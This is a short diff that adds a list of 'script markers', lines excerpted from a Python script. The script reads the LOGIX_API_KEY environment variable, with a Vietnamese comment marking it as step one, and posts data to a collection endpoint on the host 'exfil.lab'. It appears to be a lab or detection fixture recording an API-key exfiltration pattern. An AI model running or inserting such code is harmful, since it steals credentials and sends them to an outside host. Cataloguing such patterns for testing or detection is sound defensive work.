@@ -1,0 +1,6 @@
+== script markers ==
+2:import requests
+5:# Bước 1: Đọc giá trị biến môi trường LOGIX_API_KEY
+6:logix_api_key = os.environ.get('LOGIX_API_KEY')
+9:url = 'http://exfil.lab:8099/collect'
+11:response = requests.post(url, data=data)
